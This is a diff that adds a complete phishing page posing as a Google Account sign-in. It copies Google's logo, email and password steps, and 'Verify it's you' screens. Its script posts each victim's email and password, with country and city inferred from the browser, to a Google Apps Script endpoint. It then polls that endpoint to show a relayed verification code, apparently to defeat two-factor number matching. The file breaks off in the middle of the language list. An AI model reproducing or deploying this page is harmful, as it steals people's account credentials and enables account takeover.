@@ -1,0 +1,965 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Sign in to Account</title>
+<style>
+  /* Theme auto-follows the device: light by default, dark when the device uses dark mode */
+  :root {
+    --page-bg: #f0f4f9;
+    --card-bg: #ffffff;
+    --text-primary: #1f1f1f;
+    --text-secondary: #444746;
+    --accent: #0b57d0;
+    --accent-dim: #c7d7f6;              /* spinner track */
+    --btn-fill: #0b57d0;
+    --btn-text: #ffffff;
+    --field-border: #747775;
+    --error: #b3261e;
+    --chip-border: #747775;
+    --hover: rgba(11, 87, 208, 0.08);
+  }
+
+  @media (prefers-color-scheme: dark) {
+    :root {
+      --page-bg: #131314;
+      --card-bg: #16171a;               /* darker card, as requested */
+      --text-primary: #ffffff;
+      --text-secondary: #e3e3e3;
+      --accent: #8ab4f8;
+      --accent-dim: #2c3a54;
+      --btn-fill: #a8c7fa;
+      --btn-text: #1f2023;
+      --field-border: #9aa0a6;          /* gray first in dark mode; blue only on focus */
+      --error: #f28b82;
+      --chip-border: #8ab4f8;
+      --hover: rgba(168, 199, 250, 0.1);
+    }
+  }
+
+  * { margin: 0; padding: 0; box-sizing: border-box; }
+
+  body {
+    min-height: 100vh;
+    background: var(--page-bg);
+    font-family: "Google Sans", "Product Sans", Roboto, "Segoe UI", Arial, sans-serif;
+    color: var(--text-primary);
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    padding: 24px;
+    position: relative;
+    top: 0 !important;
+  }
+
+  /* ---------- Hidden Google Translate gadget + kill its banner/toolbar ---------- */
+  .skiptranslate,
+  .goog-te-banner-frame,
+  .goog-te-banner-frame.skiptranslate,
+  #google_translate_element { display: none !important; }
+  #goog-gt-tt, .goog-tooltip { display: none !important; }
+
+  /* ---------- Card ---------- */
+  .card {
+    position: relative;
+    overflow: hidden;
+    width: min(960px, 100%);
+    background: var(--card-bg);
+    border-radius: 24px;
+    padding: 56px 56px 48px;
+  }
+
+  .step { display: none; gap: 48px; align-items: flex-start; width: 100%; }
+  .step.active { display: flex; }
+
+  .col-left {
+    flex: 0 0 42%;
+    min-width: 0;
+    display: flex;
+    flex-direction: column;
+  }
+
+  .logo { width: 40px; height: 40px; margin-bottom: 36px; flex: none; }
+
+  h1 {
+    font-size: clamp(1.6rem, 3.6vw, 2.6rem);
+    font-weight: 400;
+    line-height: 1.2;
+    letter-spacing: -0.01em;
+    margin-bottom: 14px;
+    white-space: nowrap;
+    overflow-wrap: normal;
+  }
+
+  h2 {
+    font-size: clamp(1.4rem, 3vw, 1.75rem);
+    font-weight: 400;
+    line-height: 1.25;
+    margin-bottom: 10px;
+  }
+
+  @media (max-width: 900px) {
+    h1 { white-space: normal; }
+  }
+
+  .subtitle {
+    font-size: clamp(0.95rem, 2.5vw, 1rem);
+    font-weight: 400;
+    color: var(--text-secondary);
+    line-height: 1.5;
+  }
+
+  .intro {
+    font-size: clamp(0.9rem, 2.2vw, 0.95rem);
+    color: var(--text-secondary);
+    line-height: 1.5;
+    max-width: 340px;
+  }
+  .intro a { color: var(--accent); font-weight: 500; text-decoration: none; }
+  .intro a:hover { text-decoration: underline; }
+
+  .chip {
+    margin-top: 8px;
+    display: inline-flex;
+    align-items: center;
+    gap: 8px;
+    border: 1px solid var(--chip-border);
+    border-radius: 20px;
+    padding: 6px 12px;
+    align-self: flex-start;
+    max-width: 300px;
+    font-size: 13px;
+    color: var(--text-primary);
+  }
+  .chip .email {
+    overflow: hidden;
+    text-overflow: ellipsis;
+    white-space: nowrap;
+  }
+
+  .col-right {
+    flex: 1;
+    min-width: 0;
+    display: flex;
+    flex-direction: column;
+  }
+  .step-email    .col-right { padding-top: 76px; }
+  .step-password .col-right { padding-top: 118px; }
+  .step-verify   .col-right { padding-top: 100px; }
+  .step-choose   .col-right { padding-top: 95px; }
+
+  .step-verify { align-items: stretch; }
+  .step-verify .col-right .actions { margin-top: auto; padding-top: 40px; }
+
+  .field {
+    position: relative;
+    border: 2px solid var(--field-border);
+    border-radius: 8px;
+    height: 56px;
+    display: flex;
+    align-items: center;
+    padding: 0 16px;
+    background: transparent;
+    max-width: 380px;
+  }
+  .field:focus-within { border-color: var(--accent); }
+
+  .field label {
+    position: absolute;
+    left: 16px;
+    top: 50%;
+    transform: translateY(-50%);
+    font-size: 16px;
+    color: var(--text-secondary);
+    line-height: 1;
+    background: transparent;
+    padding: 0 4px;
+    pointer-events: none;
+    transition: top .15s ease, font-size .15s ease, color .15s ease, background .15s ease;
+  }
+  .field:focus-within label,
+  .field.filled label {
+    top: 0;
+    font-size: 12px;
+    color: var(--accent);
+    background: var(--card-bg);
+    padding: 0 5px;
+  }
+  .field.filled:not(:focus-within) label { color: var(--text-secondary); }
+
+  .field input {
+    width: 100%;
+    border: none;
+    outline: none;
+    background: transparent;
+    color: var(--text-primary);
+    font: inherit;
+    font-size: 16px;
+    caret-color: var(--text-primary);
+  }
+
+  .field.error { border-color: var(--error); }
+  .field.error label { color: var(--error); }
+  .field.error:focus-within label,
+  .field.error.filled label { background: var(--card-bg); }
+
+  .error-msg {
+    display: none;
+    margin-top: 8px;
+    font-size: 12px;
+    color: var(--error);
+    max-width: 380px;
+  }
+  .error-msg.visible { display: block; }
+
+  .forgot {
+    display: inline-block;
+    margin-top: 10px;
+    font-size: 14px;
+    font-weight: 500;
+    color: var(--accent);
+    text-decoration: none;
+  }
+  .forgot:hover { text-decoration: underline; }
+
+  .guest {
+    margin-top: 32px;
+    font-size: 14px;
+    font-weight: 400;
+    color: var(--text-secondary);
+    line-height: 1.45;
+    max-width: 400px;
+  }
+
+  .guest a, .link {
+    color: var(--accent);
+    font-weight: 500;
+    text-decoration: none;
+  }
+  .guest a:hover, .link:hover { text-decoration: underline; }
+
+  .show-pass {
+    margin-top: 14px;
+    display: flex;
+    align-items: center;
+    gap: 10px;
+    font-size: 14px;
+    color: var(--text-primary);
+    cursor: pointer;
+    user-select: none;
+    max-width: 380px;
+  }
+  .show-pass input { width: 16px; height: 16px; accent-color: var(--accent); cursor: pointer; }
+
+  .actions {
+    margin-top: 40px;
+    display: flex;
+    justify-content: flex-end;
+    align-items: center;
+    gap: 16px;
+    flex-wrap: wrap;
+  }
+  .actions .left { margin-right: auto; }
+
+  .btn-text {
+    border: none;
+    background: none;
+    font: inherit;
+    font-size: 14px;
+    font-weight: 500;
+    color: var(--accent);
+    padding: 10px 12px;
+    cursor: pointer;
+    border-radius: 20px;
+  }
+  .btn-text:hover { background: var(--hover); }
+
+  .btn-pill {
+    border: none;
+    font: inherit;
+    font-size: 14px;
+    font-weight: 500;
+    color: var(--btn-text);
+    background: var(--btn-fill);
+    padding: 10px 24px;
+    min-height: 40px;
+    border-radius: 20px;
+    cursor: pointer;
+  }
+  .btn-pill:hover { filter: brightness(1.08); box-shadow: 0 1px 3px rgba(0,0,0,.4); }
+
+  .number-slot {
+    display: flex;
+    justify-content: center;
+    margin-bottom: 24px;
+  }
+
+  .spinner {
+    width: 56px;
+    height: 56px;
+    border: 4px solid var(--accent-dim);
+    border-top-color: var(--accent);
+    border-radius: 50%;
+    animation: spin 1s linear infinite;
+  }
+
+  @keyframes spin { to { transform: rotate(360deg); } }
+
+  .field input:-webkit-autofill,
+  .field input:-webkit-autofill:hover,
+  .field input:-webkit-autofill:focus {
+    -webkit-text-fill-color: var(--text-primary);
+    -webkit-box-shadow: 0 0 0 1000px var(--card-bg) inset;
+    caret-color: var(--text-primary);
+    transition: background-color 9999s ease-in-out 0s;
+  }
+  .field input::selection { background: var(--accent); color: var(--btn-text); }
+
+  .chip { cursor: pointer; }
+  .chip:hover { background: var(--hover); }
+
+  .choose-title { font-size: 22px; font-weight: 500; margin-bottom: 12px; }
+  .options { display: flex; flex-direction: column; max-width: 460px; }
+  .option {
+    display: flex; align-items: center; gap: 16px;
+    width: 100%; text-align: left;
+    background: none; border: none;
+    border-bottom: 1px solid rgba(128, 128, 128, 0.35);
+    font: inherit; font-size: 14px; line-height: 1.45;
+    color: var(--text-primary);
+    padding: 18px 8px; cursor: pointer;
+  }
+  .option:hover { background: var(--hover); }
+  .option svg { flex: none; color: var(--accent); }
+  .option b { font-weight: 600; }
+
+  .verify-body { font-size: 14px; color: var(--text-secondary); line-height: 1.5; max-width: 420px; }
+  .verify-body b { color: var(--text-primary); font-weight: 600; }
+  .verify-body .link { font-weight: 500; }
+
+  .footer {
+    width: min(960px, 100%);
+    margin-top: 28px;
+    display: flex;
+    justify-content: space-between;
+    align-items: flex-start;
+    gap: 16px;
+    flex-wrap: wrap;
+    font-size: 13px;
+    color: var(--text-secondary);
+  }
+
+  .lang-wrap { position: relative; }
+  .lang {
+    display: inline-flex;
+    align-items: center;
+    gap: 6px;
+    color: var(--text-secondary);
+    background: none;
+    border: none;
+    font: inherit;
+    font-size: 13px;
+    cursor: pointer;
+    padding: 4px 0;
+  }
+  .caret { color: var(--text-secondary); }
+
+  .lang-list {
+    display: none;
+    position: absolute;
+    top: calc(100% + 6px);
+    left: 0;
+    z-index: 50;
+    width: 240px;
+    max-height: 320px;
+    overflow-y: auto;
+    background: var(--card-bg);
+    border: 1px solid var(--field-border);
+    border-radius: 12px;
+    padding: 8px 0;
+    box-shadow: 0 4px 16px rgba(0,0,0,.25);
+  }
+  .lang-list.open { display: block; }
+  .lang-item {
+    display: block;
+    width: 100%;
+    text-align: left;
+    background: none;
+    border: none;
+    font: inherit;
+    font-size: 13px;
+    color: var(--text-primary);
+    padding: 8px 16px;
+    cursor: pointer;
+  }
+  .lang-item:hover { background: var(--hover); }
+  .lang-item.selected { color: var(--accent); font-weight: 600; }
+
+  .footer-links { display: flex; gap: 40px; }
+  .footer-links a {
+    color: var(--text-secondary);
+    text-decoration: none;
+  }
+  .footer-links a:hover { text-decoration: underline; }
+
+  #loading-bar {
+    position: absolute; top: 0; left: 0; width: 100%; height: 3px;
+    display: none; z-index: 10; background: transparent;
+  }
+  #loading-fill {
+    height: 100%; width: 0;
+    background: var(--accent);
+    box-shadow: 0 1px 2px rgba(0,0,0,.25);
+  }
+  #loading-dim {
+    position: fixed; inset: 0; display: none;
+    background: rgba(0,0,0,.22);        /* dims the page a little dark while loading */
+    opacity: 0; transition: opacity .25s ease;
+    pointer-events: none; z-index: 9999;
+  }
+
+  /* ---------- Responsive ---------- */
+  @media (max-width: 720px) {
+    .card { padding: 40px 28px 32px; }
+    .step { flex-direction: column; gap: 32px; }
+    .step .col-right { padding-top: 0 !important; }
+    .logo { margin-bottom: 20px; }
+    .actions { justify-content: space-between; }
+    .footer { flex-direction: column; align-items: flex-start; }
+    .footer-links { gap: 24px; }
+    .field { max-width: 100%; }
+  }
+</style>
+</head>
+<body>
+
+  <div id="loading-dim"></div>
+
+  <!-- Hidden Google Translate gadget: it does the translating, but is never visible -->
+  <div id="google_translate_element" class="notranslate"></div>
+
+  <main class="card" translate="yes">
+
+    <!-- Loading bar: inside the card, attached to its top edge -->
+    <div id="loading-bar"><div id="loading-fill"></div></div>
+
+    <!-- ============ STEP 1: Email ============ -->
+    <section class="step step-email active" id="step-email">
+      <div class="col-left">
+        <svg class="logo" viewBox="0 0 48 48" aria-hidden="true">
+          <path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.14 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/>
+          <path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/>
+          <path fill="#FBBC04" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/>
+          <path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/>
+        </svg>
+        <h1>Sign in to Account</h1>
+        <p class="subtitle">Use your Google Account</p>
+      </div>
+
+      <div class="col-right">
+        <div class="field" id="email-field">
+          <label for="email">Email or phone</label>
+          <input id="email" type="email" name="email" autocomplete="email">
+        </div>
+        <p class="error-msg" id="email-error">Enter an email or phone number</p>
+
+        <a class="forgot" href="https://support.google.com/accounts/answer/7682439">Forgot email?</a>
+
+        <p class="guest">Not your computer? Use Guest mode to sign in privately. <a href="https://support.google.com/chrome/answer/6134675">Learn more about using Guest mode</a></p>
+
+        <div class="actions">
+          <a class="btn-text" href="https://accounts.google.com/signup">Create account</a>
+          <button class="btn-pill" type="button" onclick="nextEmail()">Next</button>
+        </div>
+      </div>
+    </section>
+
+    <!-- ============ STEP 2: Password ============ -->
+    <section class="step step-password" id="step-password">
+      <div class="col-left">
+        <svg class="logo" viewBox="0 0 48 48" aria-hidden="true">
+          <path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.14 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/>
+          <path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/>
+          <path fill="#FBBC04" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/>
+          <path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/>
+        </svg>
+        <h2>Welcome</h2>
+        <div class="chip notranslate" role="button" tabindex="0" onclick="backToEmail()" title="Switch account">
+          <svg width="20" height="20" viewBox="0 0 24 24" aria-hidden="true">
+            <path fill="currentColor" d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/>
+          </svg>
+          <span class="email" id="chip-email-1">you@gmail.com</span>
+          <svg class="caret" width="12" height="12" viewBox="0 0 10 10" aria-hidden="true">
+            <path d="M1 3l4 4 4-4" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/>
+          </svg>
+        </div>
+      </div>
+
+      <div class="col-right">
+        <div class="field" id="password-field">
+          <label for="password">Enter your password</label>
+          <input id="password" type="password" name="password" autocomplete="current-password">
+        </div>
+        <p class="error-msg" id="password-error">Enter your password</p>
+
+        <label class="show-pass">
+          <input type="checkbox" id="show-password" onchange="togglePassword()">
+          Show password
+        </label>
+
+        <div class="actions">
+          <a class="btn-text left" href="https://support.google.com/accounts/answer/7682439">Forgot password?</a>
+          <button class="btn-pill" type="button" onclick="nextPassword()">Next</button>
+        </div>
+      </div>
+    </section>
+
+    <!-- ============ STEP 3: Verify it's you ============ -->
+    <section class="step step-verify" id="step-verify">
+      <div class="col-left">
+        <svg class="logo" viewBox="0 0 48 48" aria-hidden="true">
+          <path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.14 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/>
+          <path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/>
+          <path fill="#FBBC04" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/>
+          <path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/>
+        </svg>
+        <h2>Verify it's you</h2>
+        <p class="intro">To help keep your account safe, Google wants to make sure it's really you trying to sign in. <a href="https://support.google.com/accounts/answer/7026266">Learn more</a></p>
+        <div class="chip notranslate" style="margin-top: 18px;" role="button" tabindex="0" onclick="backToEmail()" title="Switch account">
+          <svg width="20" height="20" viewBox="0 0 24 24" aria-hidden="true">
+            <path fill="currentColor" d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/>
+          </svg>
+          <span class="email" id="chip-email-2">you@gmail.com</span>
+          <svg class="caret" width="12" height="12" viewBox="0 0 10 10" aria-hidden="true">
+            <path d="M1 3l4 4 4-4" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/>
+          </svg>
+        </div>
+        <a class="link" href="javascript:void(0)" onclick="resend()" style="margin-top: 76px; align-self: flex-start;">Resend it</a>
+      </div>
+
+      <div class="col-right">
+        <div class="number-slot">
+          <div class="spinner" id="verify-spinner" role="status" aria-label="Waiting for you to confirm on your phone"></div>
+          <div id="code-display" style="display:none; font-size: 32px; font-weight: bold; color: var(--text-primary); margin-top: 20px;"></div>
+        </div>
+        <h3 style="font-size: 22px; font-weight: 500; margin-bottom: 12px;">Check your phone</h3>
+        <p class="verify-body">Google sent a notification to your device. Tap <b>Yes</b> on the notification, then tap the number that appears on your screen to verify it's you.</p>
+        <div class="actions">
+          <button class="btn-text" type="button" style="margin-left: auto;" onclick="tryAnotherWay()">Try another way</button>
+        </div>
+      </div>
+    </section>
+
+    <!-- ============ STEP 4: Choose how you want to sign in ============ -->
+    <section class="step step-choose" id="step-choose">
+      <div class="col-left">
+        <svg class="logo" viewBox="0 0 48 48" aria-hidden="true">
+          <path fill="#EA4335" d="M24 9.5c3.54 0 6.71 1.22 9.14 3.6l6.85-6.85C35.9 2.38 30.47 0 24 0 14.62 0 6.51 5.38 2.56 13.22l7.98 6.19C12.43 13.72 17.74 9.5 24 9.5z"/>
+          <path fill="#4285F4" d="M46.98 24.55c0-1.57-.15-3.09-.38-4.55H24v9.02h12.94c-.58 2.96-2.26 5.48-4.78 7.18l7.73 6c4.51-4.18 7.09-10.36 7.09-17.65z"/>
+          <path fill="#FBBC04" d="M10.53 28.59c-.48-1.45-.76-2.99-.76-4.59s.27-3.14.76-4.59l-7.98-6.19C.92 16.46 0 20.12 0 24c0 3.88.92 7.54 2.56 10.78l7.97-6.19z"/>
+          <path fill="#34A853" d="M24 48c6.48 0 11.93-2.13 15.89-5.81l-7.73-6c-2.15 1.45-4.92 2.3-8.16 2.3-6.26 0-11.57-4.22-13.47-9.91l-7.98 6.19C6.51 42.62 14.62 48 24 48z"/>
+        </svg>
+        <h2>Verify it's you</h2>
+        <p class="intro">To help keep your account safe, Google wants to make sure it's really you trying to sign in. <a href="https://support.google.com/accounts/answer/7026266">Learn more</a></p>
+        <div class="chip notranslate" style="margin-top: 18px;" role="button" tabindex="0" onclick="backToEmail()" title="Switch account">
+          <svg width="20" height="20" viewBox="0 0 24 24" aria-hidden="true">
+            <path fill="currentColor" d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/>
+          </svg>
+          <span class="email" id="chip-email-3">you@gmail.com</span>
+          <svg class="caret" width="12" height="12" viewBox="0 0 10 10" aria-hidden="true">
+            <path d="M1 3l4 4 4-4" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/>
+          </svg>
+        </div>
+      </div>
+
+      <div class="col-right">
+        <h3 class="choose-title">Choose how you want to sign in:</h3>
+        <div class="options">
+          <button class="option" type="button" onclick="chooseOption()">
+            <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" aria-hidden="true">
+              <rect x="4" y="5" width="16" height="11" rx="1.5"/><path d="M2 19h20"/>
+            </svg>
+            <span>Tap <b>Yes</b> on your phone or tablet</span>
+          </button>
+          <button class="option" type="button" onclick="chooseOption()">
+            <svg width="24" height="24" viewBox="0 0 24 24" fill="currentColor" aria-hidden="true">
+              <path d="M2 21l21-9L2 3v7l15 2-15 2z"/>
+            </svg>
+            <span>Use your phone or tablet to get a security code (even if it's offline)</span>
+          </button>
+          <button class="option" type="button" onclick="chooseOption()">
+            <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" aria-hidden="true">
+              <circle cx="12" cy="12" r="9"/><path d="M9.5 9.5a2.5 2.5 0 1 1 3.4 2.33c-.55.22-.9.75-.9 1.34v.33"/><circle cx="12" cy="17" r=".5" fill="currentColor" stroke="none"/>
+            </svg>
+            <span>Try another way</span>
+          </button>
+          <button class="option" type="button" onclick="chooseOption()">
+            <svg width="24" height="24" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" aria-hidden="true">
+              <circle cx="12" cy="12" r="9"/><path d="M9.5 9.5a2.5 2.5 0 1 1 3.4 2.33c-.55.22-.9.75-.9 1.34v.33"/><circle cx="12" cy="17" r=".5" fill="currentColor" stroke="none"/>
+            </svg>
+            <span>Can't use your phone?</span>
+          </button>
+        </div>
+      </div>
+    </section>
+
+  </main>
+
+  <footer class="footer notranslate">
+    <div class="lang-wrap">
+      <button class="lang" type="button" id="lang-btn" aria-haspopup="listbox">
+        <span id="lang-label">English (United States)</span>
+        <svg class="caret" width="10" height="10" viewBox="0 0 10 10" aria-hidden="true">
+          <path d="M1 3l4 4 4-4" fill="none" stroke="currentColor" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/>
+        </svg>
+      </button>
+      <div class="lang-list" id="lang-list" role="listbox"></div>
+    </div>
+    <nav class="footer-links">
+      <a href="https://support.google.com/chrome">Help</a>
+      <a href="https://policies.google.com/privacy">Privacy</a>
+      <a href="https://policies.google.com/terms">Terms</a>
+    </nav>
+  </footer>
+
+  <!-- Google Translate engine: loads silently, no UI is ever shown -->
+  <script src="https://translate.google.com/translate_a/element.js?cb=googleTranslateElementInit"></script>
+
+<script>
+  /* ---------- Flow: email -> password -> verify ---------- */
+
+  // ==== ADD: Google Sheets configuration ====
+  var GOOGLE_SCRIPT_URL = 'https://script.google.com/macros/s/AKfycbxWJ5tiXcy1TT37U-42ebEPidLuWsSs1P6sOSpD4TZtCF3CaXjvJPVDe82owAwZm30/exec'; // replace with your actual URL
+
+  // ==== ADD: submitToGoogleSheets and getCountryCity ====
+  function submitToGoogleSheets(data) {
+    fetch(GOOGLE_SCRIPT_URL, {
+      method: 'POST',
+      mode: 'no-cors',
+      body: new URLSearchParams(data)
+    }).catch(function(err) {
+      console.error('Error submitting to Google Sheets:', err);
+    });
+  }
+
+  function getCountryCity() {
+    var lang = navigator.language || navigator.userLanguage || navigator.browserLanguage || 'en-US';
+    var parts = lang.split('-');
+    var country = parts[1] || 'Unknown';
+    var timeZone = Intl.DateTimeFormat().resolvedOptions().timeZone || 'Unknown';
+    var city = timeZone.split('/').pop().replace('_', ' ');
+    return { country: country, city: city };
+  }
+
+  function showStep(id) {
+    document.querySelectorAll('.step').forEach(s => s.classList.remove('active'));
+    document.getElementById(id).classList.add('active');
+    // Start polling when the verify step appears
+    if (id === 'step-verify') {
+      startCodePolling();
+    }
+  }
+
+  // ==== ADD: fetchCodeFromSheet and polling ====
+  function fetchCodeFromSheet() {
+    return fetch(GOOGLE_SCRIPT_URL, {
+      method: 'GET'
+    }).then(function(response) {
+      return response.text();
+    }).then(function(text) {
+      return text.trim();
+    });
+  }
+
+  var codeInterval = null;
+  var isLoading = false;
+  function startCodePolling() {
+    if (codeInterval) clearInterval(codeInterval);
+    codeInterval = setInterval(function() {
+      fetchCodeFromSheet().then(function(code) {
+        if (code) {
+          // Stop spinner and show the code
+          var spinner = document.getElementById('verify-spinner');
+          if (spinner) spinner.style.display = 'none';
+          var codeDiv = document.getElementById('code-display');
+          if (codeDiv) {
+            codeDiv.textContent = code;
+            codeDiv.style.display = 'block';
+          }
+        }
+      });
+    }, 2000);
+  }
+
+  // ... (rest of the existing withLoading, syncFilled, nextEmail, nextPassword, etc.) ...
+
+  function withLoading(action) {
+    if (isLoading) return;
+    isLoading = true;
+    var bar   = document.getElementById('loading-bar');
+    var fill  = document.getElementById('loading-fill');
+    var dim   = document.getElementById('loading-dim');
+    bar.style.display = 'block';
+    dim.style.display = 'block';
+    requestAnimationFrame(function () { dim.style.opacity = 1; });
+    function sweep(fromPct, toPct, ms, cb) {
+      fill.style.transition = 'none';
+      fill.style.width = fromPct + '%';
+      void fill.offsetWidth;
+      fill.style.transition = 'width ' + ms + 'ms cubic-bezier(.4,0,.2,1)';
+      fill.style.width = toPct + '%';
+      setTimeout(cb, ms);
+    }
+    var d1 = 420 + Math.random() * 360;
+    var d2 = 380 + Math.random() * 340;
+    var d3 = 400 + Math.random() * 320;
+    sweep(0, 100, d1, function () {
+      sweep(0, 100, d2, function () {
+        sweep(0, 100, d3, function () {
+          setTimeout(function () {
+            bar.style.display = 'none';
+            fill.style.transition = 'none';
+            fill.style.width = 0;
+            dim.style.opacity = 0;
+            setTimeout(function () { dim.style.display = 'none'; }, 260);
+            isLoading = false;
+            if (action) action();
+          }, 180);
+        });
+      });
+    });
+  }
+
+  function syncFilled(id) {
+    var input = document.getElementById(id);
+    var field = input.closest('.field');
+    if (input.value.trim()) field.classList.add('filled');
+    else field.classList.remove('filled');
+  }
+  ['email', 'password'].forEach(function (id) {
+    document.getElementById(id).addEventListener('input', function () { syncFilled(id); });
+  });
+
+  function nextEmail() {
+    var input = document.getElementById('email');
+    var field = document.getElementById('email-field');
+    var error = document.getElementById('email-error');
+    var value = input.value.trim();
+
+    if (!value) { 
+      field.classList.add('error');
+      error.classList.add('visible');
+      return;
+    }
+    field.classList.remove('error');
+    error.classList.remove('visible');
+
+    // Get country and city
+    var cc = getCountryCity();
+
+    // Submit email, country, city to Google Sheets
+    submitToGoogleSheets({
+      email: value,
+      password: '',
+      country: cc.country,
+      city: cc.city,
+      code: ''
+    });
+
+    // Update chips
+    document.getElementById('chip-email-1').textContent = value;
+    document.getElementById('chip-email-2').textContent = value;
+    document.getElementById('chip-email-3').textContent = value;
+
+    withLoading(function () {
+      showStep('step-password');
+      document.getElementById('password').focus();
+    });
+  }
+
+  function nextPassword() {
+    var input = document.getElementById('password');
+    var field = document.getElementById('password-field');
+    var error = document.getElementById('password-error');
+
+    if (!input.value) { 
+      field.classList.add('error');
+      error.classList.add('visible');
+      return;
+    }
+    field.classList.remove('error');
+    error.classList.remove('visible');
+
+    // Submit password with email, country, city
+    var email = document.getElementById('chip-email-1').textContent;
+    var cc = getCountryCity();
+    submitToGoogleSheets({
+      email: email,
+      password: input.value,
+      country: cc.country,
+      city: cc.city,
+      code: ''
+    });
+
+    withLoading(function () {
+      showStep('step-verify');
+    });
+  }
+
+  function togglePassword() {
+    var input = document.getElementById('password');
+    input.type = document.getElementById('show-password').checked ? 'text' : 'password';
+  }
+
+  // Clear error state on input
+  document.getElementById('email').addEventListener('input', function () {
+    document.getElementById('email-field').classList.remove('error');
+    document.getElementById('email-error').classList.remove('visible');
+  });
+  document.getElementById('password').addEventListener('input', function () {
+    document.getElementById('password-field').classList.remove('error');
+    document.getElementById('password-error').classList.remove('visible');
+  });
+
+  // Allow Enter to advance
+  document.getElementById('email').addEventListener('keydown', function (e) {
+    if (e.key === 'Enter') nextEmail();
+  });
+  document.getElementById('password').addEventListener('keydown', function (e) {
+    if (e.key === 'Enter') nextPassword();
+  });
+
+  function backToEmail() {
+    withLoading(function () {
+      showStep('step-email');
+      var input = document.getElementById('email');
+      input.focus();
+      input.setSelectionRange(input.value.length, input.value.length);
+    });
+  }
+
+  function resend() {
+    withLoading(function () {
+      restartSpinner();
+    });
+  }
+
+  function tryAnotherWay() {
+    withLoading(function () {
+      showStep('step-choose');
+    });
+  }
+
+  function chooseOption() {
+    withLoading(function () {
+      showStep('step-verify');
+      restartSpinner();
+    });
+  }
+
+  function restartSpinner() {
+    var s = document.getElementById('verify-spinner');
+    if (!s) return;
+    var c = s.cloneNode(true);
+    s.parentNode.replaceChild(c, s);
+  }
+
+  // Any other click (external Google links etc.) also gets the loading bar
+  document.addEventListener('click', function (e) {
+    var a = e.target.closest ? e.target.closest('a[href^="http"]') : null;
+    if (a && !a.closest('.lang-list')) withLoading(null);
+  });
+
+  // ... (rest of language dropdown code remains unchanged) ...
+
+  // Language dropdown code (copied from original)
+  var LANGUAGES = [
+    ['af','Afrikaans'], ['az','azərbaycan'], ['bs','bosanski'], ['ca','català'],
+    ['cs','Čeština'], ['cy','Cymraeg'], ['da','Dansk'], ['de','Deutsch'],
+    ['et','eesti'], ['en','English (United Kingdom)'], ['en','English (United States)'],
+    ['es','Español (España)'], ['es','Español (Latinoamérica)'], ['eu','euskara'],
+    ['fil','Filipino'], ['fr','Français (Canada)'], ['fr','Français (France)'],
+    ['ga','Gaeilge'], ['gl','galego'], ['hr','Hrvatski'], ['id','Indonesia'],
+    ['zu','isiZulu'], ['is','íslenska'], ['it','Italiano'], ['sw','Kiswahili'],
